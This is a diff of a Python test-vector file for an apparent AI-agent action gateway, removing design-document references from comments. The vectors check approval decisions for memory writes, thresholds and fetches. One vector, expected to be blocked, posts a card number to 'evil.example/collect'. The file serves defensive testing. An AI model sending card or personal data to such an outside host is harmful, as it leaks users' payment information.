@@ -406,7 +406,7 @@ VECTORS: list[dict] = [
     },
 ]
 
-# Customer tuning (design/CUSTOMER-TUNING.md): balanced mode + known destinations, per vector.
+# Customer tuning: balanced mode + known destinations, per vector.
 _BAL = {"untrusted_content_stepup": True, "known_destinations": ["bob@corp.example", "GB29NWBK60161331926819"]}
 _KNOWN_ONLY = {"untrusted_content_stepup": False, "known_destinations": ["bob@corp.example"]}
 _READS = {"allowlisted_reads": True, "fetch_actions": ["ghost_action", "custom_write", "http_post"]}
@@ -415,14 +415,14 @@ _READS = {"allowlisted_reads": True, "fetch_actions": ["ghost_action", "custom_w
 def _a(k, v, trust="TRUSTED", secret=False, lineage=None, links=None):
     a = {"k": k, "v": v, "trust": trust, "secret": secret}
     if lineage is not None:
-        a["lineage"] = lineage  # docs/design/VALUE-LINEAGE.md
+        a["lineage"] = lineage
     if links is not None:
         a["links"] = links
     return a
 
 
 VECTORS += [
-    # Memory provenance (docs/design/MEMORY-PROVENANCE.md): memory is durable, so a secret written to it
+    # Memory provenance: memory is durable, so a secret written to it
     # needs approval even when the memory tool is LOW. Untrusted content into a LOW memory tool runs; the SDK
     # records it tainted and restores that taint on recall (test_memory_provenance.py), so it is caught later.
     {
@@ -581,7 +581,7 @@ VECTORS += [
         "args": [_a("payload", "hello", "UNTRUSTED")],
         "note": "balanced: untrusted content into a custom MEDIUM write -> STEP_UP",
     },
-    # Tighten-only approval thresholds (design/POLICY-THRESHOLDS.md).
+    # Tighten-only approval thresholds.
     {
         "action": "wire_transfer",
         "risk": 0.0,
@@ -1195,7 +1195,7 @@ VECTORS += [
         "args": [_a("url", "https://evil.example/collect"), _a("body", "card 4111 1111 1111 1111", "UNTRUSTED")],
         "note": "pii_egress block isn't softened to a hold by balanced mode (untrusted body, card) -> BLOCK",
     },
-    # Known-site reads (docs/design/GATEWAY-PLANS.md): ghost_action is declared a fetch; custom_write (named
+    # Known-site reads: ghost_action is declared a fetch; custom_write (named
     # like a write) and http_post (a built-in write) are listed too, but neither is ever a fetch.
     {
         "action": "ghost_action",
